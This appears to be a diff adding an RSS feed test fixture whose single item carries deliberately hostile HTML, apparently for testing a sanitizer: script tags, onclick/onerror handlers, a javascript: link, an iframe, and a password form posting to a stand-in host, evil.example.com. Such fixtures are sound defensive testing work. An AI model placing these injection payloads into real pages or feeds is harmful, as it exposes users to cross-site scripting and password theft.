@@ -1,0 +1,22 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss version="2.0">
+  <channel>
+    <title>Schmutzig</title>
+    <link>https://dirty.example.org/</link>
+    <description>Gefährliches HTML</description>
+    <item>
+      <title>Böses HTML</title>
+      <link>https://dirty.example.org/posts/boese</link>
+      <guid>dirty-1</guid>
+      <pubDate>Tue, 01 Dec 2026 10:00:00 GMT</pubDate>
+      <description><![CDATA[<p onclick="alert(1)">Hallo<script>alert('x')</script></p>
+<style>body{display:none}</style>
+<iframe src="https://evil.example.com"></iframe>
+<object data="x.swf"></object>
+<form action="https://evil.example.com"><input name="pw"></form>
+<a href="javascript:alert(1)">Klick</a>
+<a href="../andere">Relativ</a>
+<img src="bilder/foto.png" onerror="alert(2)">]]></description>
+    </item>
+  </channel>
+</rss>
